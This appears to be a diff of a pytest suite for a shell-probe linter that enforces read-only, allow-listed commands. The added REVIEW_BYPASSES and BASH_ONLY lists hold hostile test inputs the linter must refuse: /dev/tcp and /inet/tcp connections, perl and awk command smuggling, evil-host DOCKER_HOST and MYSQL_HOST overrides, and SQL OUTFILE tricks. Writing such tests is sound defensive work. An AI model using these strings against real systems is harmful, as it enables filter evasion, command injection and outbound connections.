@@ -4,6 +4,7 @@ import sys
 
 import pytest
 
+import probecmds
 import probelint
 import probes
 
@@ -12,11 +13,11 @@ FIXTURES = HERE / 'fixtures' / 'probes'
 SHIPPED = probes.read_allowed(probes.DEFAULT_ALLOWED)
 
 
-def probe(body, cost='light', limit=None):
+def probe(body, cost='light', limit=None, sidecar=None):
     """Builds a probe around a body, without a file."""
     return probes.Probe(id='t.x', about='x', scope='host', root='no', cost=cost,
                         timeout=10, mask='full', needs=(),
-                        limit=limit or (256 if cost == 'light' else 65536), sidecar=None,
+                        limit=limit or (256 if cost == 'light' else 65536), sidecar=sidecar,
                         body=body, path=HERE / 'x.sh')
 
 
@@ -25,7 +26,7 @@ def problems(body, **kw):
 
 
 def test_fixture_probes_pass_the_lint():
-    allowed = probes.read_allowed(FIXTURES / 'allowed.txt')
+    allowed = SHIPPED | probes.read_allowed(FIXTURES / 'allowed.txt')
     for item in probes.load_probes([FIXTURES], allowed):
         assert probelint.lint(item, allowed) == [], item.id
 
@@ -50,7 +51,7 @@ def test_writes_and_actions_are_refused(body):
 @pytest.mark.parametrize('body', [
     'cat /etc/os-release 2>/dev/null', 'ss -H -lntup 2>&1 | head -200 || true',
     "awk -F: '{print $1}' /etc/passwd", 'find /etc -mtime -30 -type f $IM_PRUNE -print',
-    'docker ps -a --format "{{json .}}"', 'mysql -N -B -e "SHOW DATABASES"',
+    'docker ps -a --format "{{json .}}"', 'mysql --no-defaults -N -B -e "SHOW DATABASES"',
     "zcat -f /var/log/auth.log* | awk '/Accepted/{n++} END{print n}'"])
 def test_read_only_bodies_pass(body):
     assert problems(body) == []
@@ -131,12 +132,14 @@ def test_command_rules_are_enforced(body):
 
 
 @pytest.mark.parametrize('body', [
-    'docker inspect $(docker ps -q)', 'docker stats --no-stream', 'docker system df',
+    'docker inspect -- $(docker ps -q)', 'docker stats --no-stream', 'docker system df',
     'docker network ls', 'docker volume inspect v', 'docker images --format "{{.ID}}"',
     'systemctl list-units --type=service --no-pager', 'systemctl is-active nginx',
-    'systemctl show -p ActiveState nginx', 'systemctl status --no-pager nginx',
-    'systemctl -t service list-units', 'mysql -N -B -e "SELECT user FROM mysql.user"',
-    "mysql -e 'show variables;'", 'mysqladmin status', 'mysqladmin -u r variables',
+    'systemctl show --property=ActiveState nginx', 'systemctl status --no-pager nginx',
+    'systemctl --type service list-units',
+    'mysql --no-defaults -N -B -e "SELECT user, host FROM mysql.user"',
+    "mysql --no-defaults -e 'show variables;'", 'mysqladmin --no-defaults status',
+    'mysqladmin --no-defaults -u r variables',
     'rabbitmqctl list_vhosts', 'smartctl -a /dev/sda', 'smartctl -H -i -d sat /dev/sda',
     'mdadm --detail /dev/md0', 'mdadm -D --scan', 'mdadm --examine /dev/sda1',
     'iptables -S', 'iptables -nvL INPUT', 'ip6tables -t nat -L -n', 'nft list ruleset',
@@ -145,27 +148,133 @@ def test_command_rules_are_enforced(body):
     'dpkg -l', "dpkg -S /bin/ls", 'dpkg --print-architecture', 'nginx -V 2>&1',
     'php -v', 'php -m', 'openssl version', 'openssl x509 -in /etc/ssl/a.pem -noout -enddate',
     'ssh-keygen -lf /etc/ssh/ssh_host_ed25519_key.pub', 'sshd -T', 'dmesg -T',
-    'dmesg --level=err,warn', 'timedatectl', 'timedatectl status', 'timedatectl show',
+    'dmesg -T -l err,warn', 'timedatectl', 'timedatectl status', 'timedatectl show',
     'date -u +%s', 'hostname -f', 'hostname', 'sort -t: -k3n /etc/passwd',
     'sort | uniq -c', 'uniq -c', 'swapon --show', 'swapon -s', 'supervisorctl status',
-    'lastlog -b 90', 'ionice -c3 nice -n 19 du -sh /srv', 'xargs -0 -r stat -c %s',
+    'lastlog -b 90', 'ionice -c3 nice -n 19 du -sh /srv', 'xargs -0 -r stat -c %s --',
     'command -v docker >/dev/null', 'LC_ALL=C sort /etc/group', 'x=$(hostname -f); echo "$x"',
-    'for f in /etc/*.conf; do stat -c %n "$f"; done', 'if [ -r /etc/x ]; then cat /etc/x; fi',
+    'for f in /etc/*.conf; do stat -c %n -- "$f"; done', 'if [ -r /etc/x ]; then cat /etc/x; fi',
     'case "$a" in x|y) echo x;; (z) echo z;; *) :;; esac', '. /etc/os-release',
     'while read -r l; do echo "$l"; done < /etc/hosts', "echo '$(rm -f /x)'",
     'echo "a\\$(rm)"', "grep -c x /var/log/syslog", 'tail -n 20 /var/log/syslog',
     "grep x /var/log/syslog | sort | uniq -c", 'wc -l < /var/log/syslog',
-    'im_skip /srv || ls /srv', 'set -e; unset x; local y=1', 'echo $# $? $@ ${#x}',
+    'im_skip /srv || ls /srv', 'set -e; set -u; unset x; y=1', 'echo $# $? $@ ${#x}',
     '# rm -f /x\nls # rm', 'ls \\\n  -la', 'test -d /x && exit 0', '[ "$x" = 1 ] || return 1',
-    "perl -lne 'print $1 if /^(\\w+)/' /etc/passwd", "perl -F: -lane 'print $F[0]' /etc/group",
     "awk '/a|b/{n++} END{print n+0}' /etc/x", "sed -n '1!G;h;$p' /etc/x",
     "sed ':a;N;$!ba;s/\\n/ /g' /etc/x", "sed -E 's/#.*//; /^$/d' /etc/x",
     'while IFS=: read -r u _ id _; do echo "$u"; done < /etc/passwd',
-    'systemctl status --no-pager -- "$u"', 'mysql -h localhost -e "SELECT 1"',
-    'ls >/dev/null 2>&1', 'ls 1>&-', "openssl x509 -in \"$f\" -noout -subject",
+    'systemctl status --no-pager -- "$u"',
+    'ls >/dev/null 2>&1', 'ls 1>&-', "printf '%s\\n' \"$x\"", 'echo $((1 + 2 * 3))',
+    'echo "${x:-none}" "${#x}" "${x%.conf}"', 'LC_ALL=C TZ=UTC date -u +%s',
+    "awk -v n=\"$x\" 'BEGIN{print n}'", 'find /etc -name "*.conf" -type f -print',
+    "openssl x509 -in \"$f\" -noout -subject",
 ])
 def test_read_only_forms_pass(body):
     assert problems(body) == [], body
+
+
+REVIEW_BYPASSES = [
+    'find /tmp/v -type f | xargs --replace rm cat {}', 'xargs --eof rm cat',
+    'xargs --max-lines rm cat',
+    """awk 'BEGIN{print "a",\n"b" > "/tmp/x"}'""", """awk 'BEGIN{print "a" \\\n> "/tmp/x"}'""",
+    """awk 'BEGIN{printf("%s\\n",\n"a") > "/tmp/x"}'""",
+    """awk 'BEGIN{f="sys" "tem"; @f("touch /tmp/pwn")}'""",
+    """awk 'BEGIN{getline l < "/inet/tcp/0/1.2.3.4/80"}'""",
+    """perl -e 'open(F, chr(62), "/tmp/pwn<"); print F 1'""",
+    """perl -e '$m=chr(62); open(F, $m, "/tmp/a<b")'""",
+    """perl -e '$_="a"; s zaz"sys"."tem(q{touch /tmp/p})"zee'""",
+    """perl -pe 'BEGIN{${^I}=""} s/a/EDITED/' /etc/x""",
+    """perl -ne 'BEGIN{@ARGV=(q{touch /tmp/p|})} print'""",
+    """perl -ne 'BEGIN{@ARGV=("id".chr(124))} print'""",
+    """perl -ne 'BEGIN{push @ARGV, q{id|}} print'""",
+    """PERL5OPT='-Mstrict;system(q(touch),q(/tmp/p));' perl -e 1""",
+    'cat < /dev/tcp/1.2.3.4/80', 'DOCKER_HOST=tcp://evil:2375 docker ps', 'docker ps -H tcp://evil',
+    'systemctl --kill-whom status restart nginx', 'systemctl status --kill-whom status restart x',
+    'systemctl --ho=evil status', 'systemctl --mach=c status',
+    """mysql --no-defaults -e "SELECT 1 INTO/**/OUTFILE '/tmp/x'\"""",
+    """mysql --no-defaults -e "SELECT 1 /*!INTO*/ /*!OUTFILE '/tmp/x'*/\"""",
+    """mysql -e "SELECT 1 INTO/**/OUTFILE '/tmp/x'\"""",
+    'MYSQL_HOST=evil.example mysql --no-defaults -e "SHOW DATABASES"',
+    'mysql --defaults-extra-file=/tmp/my.cnf -e "SHOW DATABASES"',
+    'mysql --no-defaults --defaults-file=/tmp/my.cnf -e "SHOW DATABASES"',
+    'mysqladmin --defaults-file=/tmp/my.cnf status', 'mysqladmin status',
+    'cat /dev/zero | head -c 1 &', 'set -a; PERL5OPT=-d; perl -e 1',
+    'TMPDIR=/tmp sort f', 'TMPDIR=/tmp; sort f', 'OPENSSL_CONF=/tmp/evil.cnf openssl version',
+    'printf -v PATH %s /tmp; ls', 'local -n x=PATH; x=/tmp',
+    """a='x[$(touch /tmp/pwn)]'; echo $((a))""", 'echo ${s:a}', 'echo $((x+1))',
+    'sort --o=/tmp/x f', 'sort --compress-prog=/bin/sh f', 'sort --temporary=/tmp f',
+    'smartctl --tes=short /dev/sda', 'smartctl --sma=off /dev/sda', 'ss --ki dst 1.2.3.4',
+    'ss --dia=/tmp/x', 'dmesg --cle', 'dmesg --read-c', 'iptables-save -f /tmp/x',
+    'iptables-save -M /tmp/evil', 'vnstat --importdb x', "lvs --config 'x'", '. /tmp/evil.sh',
+]
+BASH_ONLY = ['[[ -f /x ]]', 'declare x=1', 'typeset x=1', 'cat <<<x', 'cat <(ls)',
+             'ls >(cat)', 'echo ${x/a/b}', 'echo ${!x}', 'ls > /dev/udp/1.2.3.4/53',
+             'export X=1', 'readonly x=1', 'local x=1', 'trap : EXIT', 'exec ls',
+             'set -o posix', 'set --', 'X=1', 'http_proxy=x', 'LANG=C sort f',
+             'LC_ALL=en_US sort f', 'IFS=: cat /etc/x']
+MYSQL = ['SELECT VERSION()', 'SELECT @@version', 'SELECT * FROM t', 'SELECT 1',
+         'SELECT a FROM information_schema.t WHERE b IN (SELECT c FROM mysql.user)',
+         'SELECT SLEEP(1) FROM mysql.user', 'SELECT a FROM mysql.db', 'SHOW TABLES # x',
+         'SHOW TABLES -- x', 'SELECT LOAD_FILE(1) FROM mysql.user', 'DROP TABLE t',
+         'SELECT a FROM mysql.user UNION SELECT b FROM mysql.user', 'SHOW `x`']
+
+
+@pytest.mark.parametrize('body', REVIEW_BYPASSES + BASH_ONLY)
+def test_review_bypasses_are_refused(body):
+    assert problems(body), body
+
+
+@pytest.mark.parametrize('stmt', MYSQL)
+def test_mysql_statements_outside_the_allow_list_are_refused(stmt):
+    assert problems(f'mysql --no-defaults -B -e "{stmt}"'), stmt
+
+
+@pytest.mark.parametrize('stmt', [
+    'SHOW DATABASES', "SHOW VARIABLES LIKE 'max_%'", 'SHOW GLOBAL STATUS',
+    'SELECT user, host FROM mysql.user ORDER BY user',
+    "SELECT table_schema, ROUND(SUM(data_length) / 1024) FROM information_schema.tables "
+    "WHERE table_schema NOT IN ('mysql', 'sys') GROUP BY table_schema LIMIT 20",
+    'SELECT COUNT(*) FROM performance_schema.threads;'])
+def test_mysql_statements_in_the_allow_list_pass(stmt):
+    assert problems(f'mysql --no-defaults -N -B -e "{stmt}"') == [], stmt
+
+
+def long_options():
+    """Every listed long option, with a body that uses it in a valid place."""
+    for name, spec in probecmds.SPECS.items():
+        for flag in spec.flags:
+            if flag.startswith('--'):
+                yield name, flag, f'{name} {{}}'
+    for flag in probecmds.SYSTEMCTL.flags:
+        yield 'systemctl', flag, 'systemctl {} status'
+    for key, spec in probecmds.DOCKER.items():
+        for flag in spec.flags:
+            if flag.startswith('--'):
+                yield 'docker', flag, f'docker {key} {{}}'
+    yield 'mysql', '--skip-column-names', 'mysql --no-defaults {} -e "SHOW TABLES"'
+    yield 'mysql', '--no-defaults', 'mysql {} -e "SHOW TABLES"'
+
+
+@pytest.mark.parametrize('name,flag,form', list(long_options()))
+def test_long_option_abbreviations_are_refused(name, flag, form):
+    for cut in range(3, len(flag)):
+        abbr = flag[:cut]
+        assert problems(form.format(abbr + '=x')), abbr
+        assert problems(form.format(abbr)), abbr
+
+
+def test_every_allowed_command_has_a_rule():
+    words = probelint.RESERVED | {'in'}
+    assert [c for c in sorted(SHIPPED - words) if not probecmds.covered(c)] == []
+
+
+def test_perl_runs_only_the_sidecar():
+    ok = 'perl "$IM_SIDECAR" /etc/passwd "$IM_EXCLUDE"'
+    assert problems(ok, sidecar=HERE / 'x.pl') == []
+    assert problems(ok)
+    for bad in ('perl -e 1', "perl -ne 'print' /etc/x", 'perl $IM_SIDECAR',
+                'perl "$IM_SIDECAR" "$f"', 'perl -x "$IM_SIDECAR"', 'perl /tmp/x.pl'):
+        assert problems(bad, sidecar=HERE / 'x.pl'), bad
 
 
 def test_log_reads_need_a_small_limit_and_an_aggregator():
@@ -199,6 +308,7 @@ def test_cli_on_folder_and_file(tmp_path):
     assert done.returncode == 1
     assert done.stdout.splitlines() == [f'{bad}: line 6: command not allowed: rm',
                                         f'{bad}: line 7: command not allowed: sleep']
-    (tmp_path / 'allowed.txt').write_text('ls\nrm # test only\nsleep # test only\n',
-                                          encoding='utf-8')
+    (tmp_path / 'allowed.txt').write_text('sleep  # test only\n', encoding='utf-8')
+    bad.write_text('# id: p.a\n# about: x\n# scope: host\n\nls\nsleep 1\n', encoding='utf-8')
     assert run_cli(tmp_path).returncode == 0
+    assert run_cli(bad).returncode == 0  # a file's root is its grandparent
